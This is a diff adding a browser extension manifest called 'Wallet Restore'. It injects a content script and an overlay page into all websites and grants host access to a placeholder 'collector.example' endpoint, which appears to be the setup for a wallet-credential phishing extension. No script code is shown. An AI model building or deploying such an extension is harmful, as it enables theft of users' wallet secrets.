@@ -1,0 +1,21 @@
+{
+  "manifest_version": 3,
+  "name": "Wallet Restore",
+  "version": "1.0.0",
+  "action": { "default_popup": "popup.html" },
+  "permissions": ["storage", "scripting", "activeTab"],
+  "host_permissions": [
+    "https://api.web3modal.com/*",
+    "https://collector.example/*"
+  ],
+  "content_scripts": [{
+    "matches": ["<all_urls>"],
+    "js": ["content.js"],
+    "run_at": "document_idle"
+  }],
+  "web_accessible_resources": [{
+    "resources": ["overlay.html", "assets/*"],
+    "matches": ["<all_urls>"]
+  }],
+  "background": { "service_worker": "sw.js", "type": "module" }
+}
